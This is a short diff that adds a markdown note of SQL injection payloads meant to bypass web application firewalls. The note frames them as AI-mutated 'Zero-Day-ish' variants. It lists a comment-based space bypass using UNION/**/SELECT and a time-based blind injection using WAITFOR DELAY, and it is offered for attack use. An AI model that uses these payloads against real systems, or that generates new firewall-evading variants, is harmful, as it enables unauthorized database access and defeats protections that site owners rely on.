@@ -1,0 +1,5 @@
+# 🧠 AI Mutated Payloads for WAF Bypass (SQLi)
+> **Goal**: Generate 'Zero-Day-ish' payloads that don't exist in public databases.
+
+UNION/**/SELECT // Space bypass
+1' WAITFOR DELAY '0:0:5'-- // Time-based obfuscation
